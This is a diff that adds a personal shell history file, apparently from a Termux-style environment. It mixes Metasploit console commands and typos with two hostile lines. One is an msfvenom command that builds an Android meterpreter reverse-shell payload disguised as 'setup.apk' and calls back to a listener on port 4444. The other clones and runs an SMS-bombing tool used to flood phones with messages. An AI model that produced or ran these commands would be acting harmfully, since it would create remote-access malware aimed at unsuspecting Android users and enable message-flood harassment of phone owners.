@@ -1,0 +1,24 @@
+db_status
+help
+clear
+banear
+ifconfig
+clear
+ifconfig
+clear
+ifconfig
+msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.0.104_IP LPORT=4444 -o setup.apk
+ls
+msfinstall
+banar
+banner
+help
+exit
+clear
+bannar
+banner
+cd ~
+git clone https://github.com/Hishamm99/SMS-BOMBER-BD.git
+cd SMS-BOMBER-BD
+python3 main.py --break-system-packages
+exit
